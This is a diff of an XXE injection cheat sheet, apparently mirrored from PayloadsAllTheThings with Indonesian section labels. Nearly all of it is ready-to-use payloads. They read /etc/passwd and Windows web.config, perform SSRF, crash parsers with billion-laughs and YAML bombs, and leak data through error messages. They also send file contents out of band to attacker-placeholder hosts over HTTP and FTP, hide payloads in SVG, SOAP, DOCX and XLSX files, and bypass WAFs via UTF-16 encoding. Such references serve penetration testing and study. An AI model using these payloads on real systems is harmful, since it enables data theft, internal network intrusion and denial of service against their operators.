@@ -1,24 +1,30 @@
 # XXE Injection
 
-Source page: https://hexbrainai.com/payloads/XXE%20Injection
+---
 
-## Overview
+> Kategori: **Injection & Parsing** · Total Bab: **28** · Sumber: https://hexbrainai.com/payloads/XXE%20Injection
+
+---
+
+## 1. Overview
 
 > An XML External Entity attack is a type of attack against an application that parses XML input and allows XML entities. XML entities can be used to tell the XML parser to fetch specific content on the server.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xml-external-entity
 
-## Tools
+---
 
-- staaldraad/xxeftp - A mini webserver with FTP support for XXE payloads
-- lc/230-OOB - An Out-of-Band XXE server for retrieving file contents over FTP and payload generation via http://xxe.sh/
-- enjoiz/XXEinjector - Tool for automatic exploitation of XXE vulnerability using direct and different out of band methods
-- BuffaloWill/oxml_xxe - A tool for embedding XXE/XML exploits into different filetypes (DOCX/XLSX/PPTX, ODT/ODG/ODP/ODS, SVG, XML, PDF, JPG, GIF)
-- whitel1st/docem - Utility to embed XXE and XSS payloads in docx,odt,pptx,etc
-- bytehope/wwe - PoC tool (based on wrapwrap & lightyear ) to demonstrate XXE in PHP with only LIBXML_DTDLOAD or LIBXML_DTDATTR flag set
+## 2. Tools
 
-Sources:
+- [staaldraad/xxeftp](https://github.com/staaldraad/xxeserv) - A mini webserver with FTP support for XXE payloads
+- [lc/230-OOB](https://github.com/lc/230-OOB) - An Out-of-Band XXE server for retrieving file contents over FTP and payload generation via [http://xxe.sh/](http://xxe.sh/)
+- [enjoiz/XXEinjector](https://github.com/enjoiz/XXEinjector) - Tool for automatic exploitation of XXE vulnerability using direct and different out of band methods
+- [BuffaloWill/oxml_xxe](https://github.com/BuffaloWill/oxml_xxe) - A tool for embedding XXE/XML exploits into different filetypes (DOCX/XLSX/PPTX, ODT/ODG/ODP/ODS, SVG, XML, PDF, JPG, GIF)
+- [whitel1st/docem](https://github.com/whitel1st/docem) - Utility to embed XXE and XSS payloads in docx,odt,pptx,etc
+- [bytehope/wwe](https://github.com/bytehope/wwe) - PoC tool (based on wrapwrap & lightyear ) to demonstrate XXE in PHP with only LIBXML_DTDLOAD or LIBXML_DTDATTR flag set
+
+**Referensi:**
 - https://github.com/staaldraad/xxeserv
 - https://github.com/lc/230-OOB
 - http://xxe.sh/
@@ -28,33 +34,17 @@ Sources:
 - https://github.com/bytehope/wwe
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#tools
 
-## Detect The Vulnerability
+---
 
-Internal Entity
-: If an entity is declared within a DTD it is called an internal entity.
-Syntax:
-<!ENTITY entity_name "entity_value">
+## 3. Detect The Vulnerability
 
-External Entity
-: If an entity is declared outside a DTD it is called an external entity. Identified by
-SYSTEM
-.
-Syntax:
-<!ENTITY entity_name SYSTEM "entity_value">
+**Internal Entity**: If an entity is declared within a DTD it is called an internal entity. Syntax: `<!ENTITY entity_name "entity_value">`
 
-Basic entity test, when the XML parser parses the external entities the result should contain "John" in
-firstName
-and "Doe" in
-lastName
-. Entities are defined inside the
-DOCTYPE
-element.
+**External Entity**: If an entity is declared outside a DTD it is called an external entity. Identified by `SYSTEM`. Syntax: `<!ENTITY entity_name SYSTEM "entity_value">`
 
-html / xml
-6 lines
-Copy
+Basic entity test, when the XML parser parses the external entities the result should contain "John" in `firstName` and "Doe" in `lastName`. Entities are defined inside the `DOCTYPE` element.
 
-```
+```html
 <!--?xml version="1.0" ?-->
 <!DOCTYPE replace [<!ENTITY example "Doe"> ]>
  <userInfo>
@@ -63,38 +53,29 @@ Copy
  </userInfo>
 ```
 
-It might help to set the
-Content-Type: application/xml
-in the request when sending XML payload to the server.
+It might help to set the `Content-Type: application/xml` in the request when sending XML payload to the server.
 
 These are different types of entities in XML:
 
 | Type | Prefix | Where usable |
 | --- | --- | --- |
-| General entity | &name; | Inside XML document content |
-| Parameter entity | %name; | Only inside the DTD |
+| General entity | `&name;` | Inside XML document content |
+| Parameter entity | `%name;` | Only inside the DTD |
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#detect-the-vulnerability
 
-## Exploiting XXE to Retrieve Files > Classic XXE
+---
 
-We try to display the content of the file
-/etc/passwd
-.
+## 4. Exploiting XXE to Retrieve Files > Classic XXE
 
-html / xml
-Copy
+We try to display the content of the file `/etc/passwd`.
 
-```
+```html
 <?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><root>&test;</root>
 ```
 
-html / xml
-6 lines
-Copy
-
-```
+```html
 <?xml version="1.0"?>
 <!DOCTYPE data [
 <!ELEMENT data (#ANY)>
@@ -103,65 +84,46 @@ Copy
 <data>&file;</data>
 ```
 
-html / xml
-4 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="ISO-8859-1"?>
   <!DOCTYPE foo [
   <!ELEMENT foo ANY >
   <!ENTITY xxe SYSTEM "file:///etc/passwd" >]><foo>&xxe;</foo>
 ```
 
-html / xml
-4 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="ISO-8859-1"?>
 <!DOCTYPE foo [
   <!ELEMENT foo ANY >
   <!ENTITY xxe SYSTEM "file:///c:/boot.ini" >]><foo>&xxe;</foo>
 ```
 
-:warning:
-SYSTEM
-and
-PUBLIC
-are almost synonym.
+:warning: `SYSTEM` and `PUBLIC` are almost synonym.
 
-ps1
-2 lines
-Copy
-
-```
+```shell
 <!ENTITY % xxe PUBLIC "Random Text" "URL">
 <!ENTITY xxe PUBLIC "Any TEXT" "URL">
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#classic-xxe
 
-## Exploiting XXE to Retrieve Files > Classic XXE Base64 Encoded
+---
 
-html / xml
-Copy
+## 5. Exploiting XXE to Retrieve Files > Classic XXE Base64 Encoded
 
-```
+```html
 <!DOCTYPE test [ <!ENTITY % init SYSTEM "data://text/plain;base64,ZmlsZTovLy9ldGMvcGFzc3dk"> %init; ]><foo/>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#classic-xxe-base64-encoded
 
-## Exploiting XXE to Retrieve Files > PHP Wrapper Inside XXE
+---
 
-html / xml
-10 lines
-Copy
+## 6. Exploiting XXE to Retrieve Files > PHP Wrapper Inside XXE
 
-```
+```html
 <!DOCTYPE replace [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
 <contacts>
   <contact>
@@ -174,11 +136,7 @@ Copy
 </contacts>
 ```
 
-html / xml
-6 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="ISO-8859-1"?>
 <!DOCTYPE foo [
 <!ELEMENT foo ANY >
@@ -187,40 +145,30 @@ Copy
 <foo>&xxe;</foo>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#php-wrapper-inside-xxe
 
-## Exploiting XXE to Retrieve Files > XInclude Attacks
+---
 
-When you can't modify the
-DOCTYPE
-element use the
-XInclude
-to target
+## 7. Exploiting XXE to Retrieve Files > XInclude Attacks
 
-html / xml
-2 lines
-Copy
+When you can't modify the **DOCTYPE** element use the **XInclude** to target
 
-```
+```html
 <foo xmlns:xi="http://www.w3.org/2001/XInclude">
 <xi:include parse="text" href="file:///etc/passwd"/></foo>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xinclude-attacks
 
-## Exploiting XXE to Perform SSRF Attacks
+---
 
-XXE can be combined with the
-SSRF vulnerability
-to target another service on the network.
+## 8. Exploiting XXE to Perform SSRF Attacks
 
-html / xml
-6 lines
-Copy
+XXE can be combined with the [SSRF vulnerability](https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery) to target another service on the network.
 
-```
+```html
 <?xml version="1.0" encoding="ISO-8859-1"?>
 <!DOCTYPE foo [
 <!ELEMENT foo ANY >
@@ -229,24 +177,24 @@ Copy
 <foo>&xxe;</foo>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#exploiting-xxe-to-perform-ssrf-attacks
 
-## Exploiting XXE to Perform a Denial of Service
+---
+
+## 9. Exploiting XXE to Perform a Denial of Service
 
 :warning: : These attacks might kill the service or the server, do not use them on the production.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#exploiting-xxe-to-perform-a-denial-of-service
 
-## Exploiting XXE to Perform a Denial of Service > Billion Laugh Attack
+---
 
-html / xml
-8 lines
-Copy
+## 10. Exploiting XXE to Perform a Denial of Service > Billion Laugh Attack
 
-```
+```html
 <!DOCTYPE data [
 <!ENTITY a0 "dos" >
 <!ENTITY a1 "&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;&a0;">
@@ -257,16 +205,14 @@ Copy
 <data>&a4;</data>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#billion-laugh-attack
 
-## Exploiting XXE to Perform a Denial of Service > YAML Attack
+---
 
-html / xml
-9 lines
-Copy
+## 11. Exploiting XXE to Perform a Denial of Service > YAML Attack
 
-```
+```html
 a: &a ["lol","lol","lol","lol","lol","lol","lol","lol","lol"]
 b: &b [*a,*a,*a,*a,*a,*a,*a,*a,*a]
 c: &c [*b,*b,*b,*b,*b,*b,*b,*b,*b]
@@ -278,18 +224,16 @@ h: &h [*g,*g,*g,*g,*g,*g,*g,*g,*g]
 i: &i [*h,*h,*h,*h,*h,*h,*h,*h,*h]
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#yaml-attack
 
-## Exploiting XXE to Perform a Denial of Service > Parameters Laugh Attack
+---
+
+## 12. Exploiting XXE to Perform a Denial of Service > Parameters Laugh Attack
 
 A variant of the Billion Laughs attack, using delayed interpretation of parameter entities, by Sebastian Pipping.
 
-html / xml
-8 lines
-Copy
-
-```
+```html
 <!DOCTYPE r [
   <!ENTITY % pe_1 "<!---->">
   <!ENTITY % pe_2 "&#37;pe_1;<!---->&#37;pe_1;">
@@ -300,18 +244,16 @@ Copy
 <r/>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#parameters-laugh-attack
 
-## Exploiting Error Based XXE > Error Based - Using Local DTD File
+---
+
+## 13. Exploiting Error Based XXE > Error Based - Using Local DTD File
 
 If error based exfiltration is possible, you can still rely on a local DTD to do concatenation tricks. Payload to confirm that error message include filename.
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <!DOCTYPE root [
     <!ENTITY % local_dtd SYSTEM "file:///abcxyz/">
     %local_dtd;
@@ -319,23 +261,19 @@ Copy
 <root></root>
 ```
 
-- GoSecure/dtd-finder - List DTDs and generate XXE payloads using those local DTDs.
+- [GoSecure/dtd-finder](https://github.com/GoSecure/dtd-finder/blob/master/list/xxe_payloads.md) - List DTDs and generate XXE payloads using those local DTDs.
 
-Sources:
+**Referensi:**
 - https://github.com/GoSecure/dtd-finder/blob/master/list/xxe_payloads.md
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#error-based---using-local-dtd-file
 
-## Exploiting Error Based XXE > Error Based - Using Local DTD File > Linux Local DTD
+---
 
-Short list of DTD files already stored on Linux systems; list them with
-locate .dtd
-:
+## 14. Exploiting Error Based XXE > Error Based - Using Local DTD File > Linux Local DTD
 
-html / xml
-5 lines
-Copy
+Short list of DTD files already stored on Linux systems; list them with `locate .dtd`:
 
-```
+```html
 /usr/share/xml/fontconfig/fonts.dtd
 /usr/share/xml/scrollkeeper/dtds/scrollkeeper-omf.dtd
 /usr/share/xml/svg/svg10.dtd
@@ -343,20 +281,11 @@ Copy
 /usr/share/yelp/dtd/docbookx.dtd
 ```
 
-The file
-/usr/share/xml/fontconfig/fonts.dtd
-has an injectable entity
-%constant
-at line 148:
-<!ENTITY % constant 'int|double|string|matrix|bool|charset|langset|const'>
+The file `/usr/share/xml/fontconfig/fonts.dtd` has an injectable entity `%constant` at line 148: `<!ENTITY % constant 'int|double|string|matrix|bool|charset|langset|const'>`
 
 The final payload becomes:
 
-html / xml
-11 lines
-Copy
-
-```
+```html
 <!DOCTYPE message [
     <!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd">
     <!ENTITY % constant 'aaa)>
@@ -370,32 +299,55 @@ Copy
 <message>Text</message>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#linux-local-dtd
 
-## Exploiting Error Based XXE > Error Based - Using Local DTD File > Windows Local DTD
+---
 
-Payloads from
-infosec-au/xxe-windows.md
-.
+## 15. Exploiting Error Based XXE > Error Based - Using Local DTD File > Windows Local DTD
 
-- Disclose local file html / xml 11 lines Copy 1 2 3 4 5 6 7 8 9 10 11 <!DOCTYPE doc [ <!ENTITY % local_dtd SYSTEM "file:///C:\Windows\System32\wbem\xml\cim20.dtd" > <!ENTITY % SuperClass '> <!ENTITY &#x25; file SYSTEM "file://D:\webserv2\services\web.config"> <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file://t/#&#x25;file;&#x27;>"> &#x25;eval; &#x25;error; <!ENTITY test "test"' > %local_dtd; ]> < xxx > anything </ xxx >
-- Disclose HTTP Response html / xml 11 lines Copy 1 2 3 4 5 6 7 8 9 10 11 <!DOCTYPE doc [ <!ENTITY % local_dtd SYSTEM "file:///C:\Windows\System32\wbem\xml\cim20.dtd" > <!ENTITY % SuperClass '> <!ENTITY &#x25; file SYSTEM "https://erp.company.com"> <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file://test/#&#x25;file;&#x27;>"> &#x25;eval; &#x25;error; <!ENTITY test "test"' > %local_dtd; ]> < xxx > anything </ xxx >
+Payloads from [infosec-au/xxe-windows.md](https://gist.github.com/infosec-au/2c60dc493053ead1af42de1ca3bdcc79).
 
-Sources:
+- Disclose local file
+  ```html
+  <!DOCTYPE doc [
+      <!ENTITY % local_dtd SYSTEM "file:///C:\Windows\System32\wbem\xml\cim20.dtd">
+      <!ENTITY % SuperClass '>
+          <!ENTITY &#x25; file SYSTEM "file://D:\webserv2\services\web.config">
+          <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file://t/#&#x25;file;&#x27;>">
+          &#x25;eval;
+          &#x25;error;
+        <!ENTITY test "test"'
+      >
+      %local_dtd;
+    ]><xxx>anything</xxx>
+  ```
+- Disclose HTTP Response
+  ```html
+  <!DOCTYPE doc [
+      <!ENTITY % local_dtd SYSTEM "file:///C:\Windows\System32\wbem\xml\cim20.dtd">
+      <!ENTITY % SuperClass '>
+          <!ENTITY &#x25; file SYSTEM "https://erp.company.com">
+          <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file://test/#&#x25;file;&#x27;>">
+          &#x25;eval;
+          &#x25;error;
+        <!ENTITY test "test"'
+      >
+      %local_dtd;
+    ]><xxx>anything</xxx>
+  ```
+
+**Referensi:**
 - https://gist.github.com/infosec-au/2c60dc493053ead1af42de1ca3bdcc79
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#windows-local-dtd
 
-## Exploiting Error Based XXE > Error Based - Using Remote DTD
+---
 
-Payload to trigger the XXE
-:
+## 16. Exploiting Error Based XXE > Error Based - Using Remote DTD
 
-html / xml
-6 lines
-Copy
+**Payload to trigger the XXE**:
 
-```
+```html
 <?xml version="1.0" ?>
 <!DOCTYPE message [
     <!ENTITY % ext SYSTEM "http://[ATTACKER.DOMAIN.TLD]/ext.dtd">
@@ -404,28 +356,18 @@ Copy
 <message></message>
 ```
 
-Content of ext.dtd
-:
+**Content of ext.dtd**:
 
-html / xml
-4 lines
-Copy
-
-```
+```html
 <!ENTITY % file SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">
 %eval;
 %error;
 ```
 
-Alternative content of ext.dtd
-:
+**Alternative content of ext.dtd**:
 
-html / xml
-4 lines
-Copy
-
-```
+```html
 <!ENTITY % data SYSTEM "file:///etc/passwd">
 <!ENTITY % eval "<!ENTITY &#x25; leak SYSTEM '%data;:///'>">
 %eval;
@@ -434,30 +376,30 @@ Copy
 
 Let's break down the payload:
 
-1. <!ENTITY % file SYSTEM "file:///etc/passwd"> This line defines an external entity named file that references the content of the file /etc/passwd (a Unix-like system file containing user account details).
-2. <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>"> This line defines an entity eval that holds another entity definition. This other entity (error) is meant to reference a nonexistent file and append the content of the file entity (the /etc/passwd content) to the end of the file path. The &#x25; is a URL-encoded ' % ' used to reference an entity inside an entity definition.
-3. %eval; This line uses the eval entity, which causes the entity error to be defined.
-4. %error; Finally, this line uses the error entity, which attempts to access a nonexistent file with a path that includes the content of /etc/passwd . Since the file doesn't exist, an error will be thrown. If the application reports back the error to the user and includes the file path in the error message, then the content of /etc/passwd would be disclosed as part of the error message, revealing sensitive information.
+1. `<!ENTITY % file SYSTEM "file:///etc/passwd">` This line defines an external entity named file that references the content of the file /etc/passwd (a Unix-like system file containing user account details).
+2. `<!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>">` This line defines an entity eval that holds another entity definition. This other entity (error) is meant to reference a nonexistent file and append the content of the file entity (the `/etc/passwd` content) to the end of the file path. The `&#x25;` is a URL-encoded '`%`' used to reference an entity inside an entity definition.
+3. `%eval;` This line uses the eval entity, which causes the entity error to be defined.
+4. `%error;` Finally, this line uses the error entity, which attempts to access a nonexistent file with a path that includes the content of `/etc/passwd`. Since the file doesn't exist, an error will be thrown. If the application reports back the error to the user and includes the file path in the error message, then the content of `/etc/passwd` would be disclosed as part of the error message, revealing sensitive information.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#error-based---using-remote-dtd
 
-## Exploiting Blind XXE to Exfiltrate Data Out of Band
+---
+
+## 17. Exploiting Blind XXE to Exfiltrate Data Out of Band
 
 Sometimes you won't have a result outputted in the page but you can still extract the data with an out of band attack.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#exploiting-blind-xxe-to-exfiltrate-data-out-of-band
 
-## Exploiting Blind XXE to Exfiltrate Data Out of Band > Basic Blind XXE
+---
+
+## 18. Exploiting Blind XXE to Exfiltrate Data Out of Band > Basic Blind XXE
 
 The easiest way to test for a blind XXE is to try to load a remote resource such as a callback endpoint controlled by the tester.
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <?xml version="1.0" ?>
 <!DOCTYPE root [
 <!ENTITY % ext SYSTEM "http://[ATTACKER.DOMAIN.TLD]/x"> %ext;
@@ -465,26 +407,14 @@ Copy
 <r></r>
 ```
 
-html / xml
-2 lines
-Copy
-
-```
+```html
 <!DOCTYPE root [<!ENTITY test SYSTEM 'http://[ATTACKER.DOMAIN.TLD]'>]>
 <root>&test;</root>
 ```
 
-Send the content of
-/etc/passwd
-to
-http://[ATTACKER.DOMAIN.TLD]
-, you may receive only the first line.
+Send the content of `/etc/passwd` to `http://[ATTACKER.DOMAIN.TLD]`, you may receive only the first line.
 
-html / xml
-8 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="ISO-8859-1"?>
 <!DOCTYPE foo [
 <!ELEMENT foo ANY >
@@ -495,18 +425,16 @@ Copy
 <foo>&callhome;</foo>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#basic-blind-xxe
 
-## Exploiting Blind XXE to Exfiltrate Data Out of Band > Out of Band XXE
+---
+
+## 19. Exploiting Blind XXE to Exfiltrate Data Out of Band > Out of Band XXE
 
 > Yunusov, 2013
 
-html / xml
-8 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="utf-8"?>
 <!DOCTYPE data SYSTEM "http://[ATTACKER.DOMAIN.TLD]/parameterEntity_oob.dtd">
 <data>&send;</data>
@@ -517,16 +445,14 @@ File stored on http://[ATTACKER.DOMAIN.TLD]/parameterEntity_oob.dtd
 %all;
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#out-of-band-xxe
 
-## Exploiting Blind XXE to Exfiltrate Data Out of Band > XXE OOB with DTD and PHP Filter
+---
 
-html / xml
-12 lines
-Copy
+## 20. Exploiting Blind XXE to Exfiltrate Data Out of Band > XXE OOB with DTD and PHP Filter
 
-```
+```html
 <?xml version="1.0" ?>
 <!DOCTYPE r [
 <!ELEMENT r ANY >
@@ -541,21 +467,19 @@ File stored on http://10.10.10.10/dtd.xml
 <!ENTITY % param1 "<!ENTITY exfil SYSTEM 'http://10.10.10.10/dtd.xml?%data;'>">
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-oob-with-dtd-and-php-filter
 
-## Exploiting Blind XXE to Exfiltrate Data Out of Band > XXE OOB with Apache Karaf
+---
+
+## 21. Exploiting Blind XXE to Exfiltrate Data Out of Band > XXE OOB with Apache Karaf
 
 CVE-2018-11788 affecting versions:
 
 - Apache Karaf <= 4.2.1
 - Apache Karaf <= 4.1.6
 
-html / xml
-7 lines
-Copy
-
-```
+```html
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE doc [<!ENTITY % dtd SYSTEM "http://[ATTACKER.DOMAIN.TLD]"> %dtd;]
 <features name="my-features" xmlns="http://karaf.apache.org/xmlns/features/v1.3.0" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
@@ -565,25 +489,27 @@ Copy
 </features>
 ```
 
-Send the XML file to the
-deploy
-folder.
+Send the XML file to the `deploy` folder.
 
-Ref.
-brianwrf/CVE-2018-11788
+Ref. [brianwrf/CVE-2018-11788](https://github.com/brianwrf/CVE-2018-11788)
 
-Sources:
+**Referensi:**
 - https://github.com/brianwrf/CVE-2018-11788
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-oob-with-apache-karaf
 
-## WAF Bypasses > Bypass via Character Encoding
+---
+
+## 22. WAF Bypasses > Bypass via Character Encoding
 
 XML parsers uses 4 methods to detect encoding:
 
-- HTTP Content Type: Content-Type: text/xml; charset=utf-8
+- HTTP Content Type: `Content-Type: text/xml; charset=utf-8`
 - Reading Byte Order Mark (BOM)
-- Reading first symbols of document UTF-8 (3C 3F 78 6D) UTF-16BE (00 3C 00 3F) UTF-16LE (3C 00 3F 00)
-- XML declaration: <?xml version="1.0" encoding="UTF-8"?>
+- Reading first symbols of document
+  - UTF-8 (3C 3F 78 6D)
+  - UTF-16BE (00 3C 00 3F)
+  - UTF-16LE (3C 00 3F 00)
+- XML declaration: `<?xml version="1.0" encoding="UTF-8"?>`
 
 | Encoding | BOM | Example |  |
 | --- | --- | --- | --- |
@@ -591,47 +517,31 @@ XML parsers uses 4 methods to detect encoding:
 | UTF-16BE | FE FF | FE FF 00 3C 00 3F 00 78 00 6D 00 6C | ...<.?.x.m.l |
 | UTF-16LE | FF FE | FF FE 3C 00 3F 00 78 00 6D 00 6C 00 | ..<.?.x.m.l. |
 
-Example
-: We can convert the payload to
-UTF-16
-using
-iconv
-to bypass some WAF:
+**Example**: We can convert the payload to `UTF-16` using [iconv](https://man7.org/linux/man-pages/man1/iconv.1.html) to bypass some WAF:
 
-shell
-Copy
-
-```
+```shell
 cat utf8exploit.xml | iconv -f UTF-8 -t UTF-16BE > utf16exploit.xml
 ```
 
-Sources:
+**Referensi:**
 - https://man7.org/linux/man-pages/man1/iconv.1.html
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#bypass-via-character-encoding
 
-## WAF Bypasses > XXE on JSON Endpoints
+---
 
-In the HTTP request try to switch the
-Content-Type
-from
-JSON
-to
-XML
-,
+## 23. WAF Bypasses > XXE on JSON Endpoints
+
+In the HTTP request try to switch the `Content-Type` from **JSON** to **XML**,
 
 | Content Type | Data |
 | --- | --- |
-| application/json | {"search":"name","value":"test"} |
-| application/xml | <?xml version="1.0" encoding="UTF-8" ?><root><search>name</search><value>data</value></root> |
+| `application/json` | `{"search":"name","value":"test"}` |
+| `application/xml` | `<?xml version="1.0" encoding="UTF-8" ?><root><search>name</search><value>data</value></root>` |
 
-- XML documents must contain one root ( <root> ) element that is the parent of all other elements.
+- XML documents must contain one root (`<root>`) element that is the parent of all other elements.
 - The data must be converted to XML too, otherwise the server will respond with an error.
 
-json
-5 lines
-Copy
-
-```
+```json
 {
   "errors":{
     "errorMessage":"org.xml.sax.SAXParseException: XML document structures must start and end within the same entity."
@@ -639,32 +549,25 @@ Copy
 }
 ```
 
-- NetSPI/Content-Type Converter
+- [NetSPI/Content-Type Converter](https://github.com/NetSPI/Burp-Extensions/releases/tag/1.4)
 
-Sources:
+**Referensi:**
 - https://github.com/NetSPI/Burp-Extensions/releases/tag/1.4
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-on-json-endpoints
 
-## XXE in Exotic Files > XXE Inside SVG
+---
 
-html / xml
-3 lines
-Copy
+## 24. XXE in Exotic Files > XXE Inside SVG
 
-```
+```html
 <svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="300" version="1.1" height="200">
     <image xlink:href="expect://ls" width="200" height="200"></image>
 </svg>
 ```
 
-Classic
-:
+**Classic**:
 
-html / xml
-5 lines
-Copy
-
-```
+```html
 <?xml version="1.0" standalone="yes"?>
 <!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/hostname" > ]>
 <svg width="128px" height="128px" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" version="1.1">
@@ -672,17 +575,11 @@ Copy
 </svg>
 ```
 
-OOB via SVG rasterization
-:
+**OOB via SVG rasterization**:
 
-xxe.svg
-:
+*xxe.svg*:
 
-html / xml
-19 lines
-Copy
-
-```
+```html
 <?xml version="1.0" standalone="yes"?>
 <!DOCTYPE svg [
 <!ELEMENT svg ANY >
@@ -704,28 +601,21 @@ Copy
 </svg>
 ```
 
-xxe.xml
-:
+*xxe.xml*:
 
-html / xml
-2 lines
-Copy
-
-```
+```html
 <!ENTITY % data SYSTEM "php://filter/convert.base64-encode/resource=/etc/hostname">
 <!ENTITY % param1 "<!ENTITY exfil SYSTEM 'ftp://10.10.10.10:2121/%data;'>">
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-inside-svg
 
-## XXE in Exotic Files > XXE Inside SOAP
+---
 
-html / xml
-5 lines
-Copy
+## 25. XXE in Exotic Files > XXE Inside SOAP
 
-```
+```html
 <soap:Body>
   <foo>
   <![CDATA[<!DOCTYPE doc [<!ENTITY % dtd SYSTEM "http://10.10.10.10:22/"> %dtd;]><xxx/>]]>
@@ -733,28 +623,27 @@ Copy
 </soap:Body>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-inside-soap
 
-## XXE in Exotic Files > XXE Inside DOCX file
+---
+
+## 26. XXE in Exotic Files > XXE Inside DOCX file
 
 Format of an Open XML file (inject the payload in any .xml file):
 
 - /_rels/.rels
 - [Content_Types].xml
-- Default Main Document Part /word/document.xml /ppt/presentation.xml /xl/workbook.xml
+- Default Main Document Part
+  - /word/document.xml
+  - /ppt/presentation.xml
+  - /xl/workbook.xml
 
-Then update the file
-zip -u xxe.docx [Content_Types].xml
+Then update the file `zip -u xxe.docx [Content_Types].xml`
 
-Tool :
-https://github.com/BuffaloWill/oxml_xxe
+Tool : [https://github.com/BuffaloWill/oxml_xxe](https://github.com/BuffaloWill/oxml_xxe)
 
-html / xml
-7 lines
-Copy
-
-```
+```html
 DOCX/XLSX/PPTX
 ODT/ODG/ODP/ODS
 SVG
@@ -764,19 +653,17 @@ JPG (experimental)
 GIF (experimental)
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/BuffaloWill/oxml_xxe
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md#xxe-inside-docx-file
 
-## XXE in Exotic Files > XXE Inside XLSX file
+---
+
+## 27. XXE in Exotic Files > XXE Inside XLSX file
 
 Structure of the XLSX:
 
-ps1
-15 lines
-Copy
-
-```
+```shell
 $ 7z l xxe.xlsx
 [...]
    Date      Time    Attr         Size   Compressed  Name
@@ -794,127 +681,63 @@ $ 7z l xxe.xlsx
 2021-10-17 15:19:00              11216         3586  9 files
 ```
 
-Extract Excel file:
-7z x -oXXE xxe.xlsx
+Extract Excel file: `7z x -oXXE xxe.xlsx`
 
 Rebuild Excel file:
 
-ps1
-2 lines
-Copy
-
-```
+```shell
 cd XXE
 zip -r -u ../xxe.xlsx *
 ```
 
-Warning: Use
-zip -u
-(
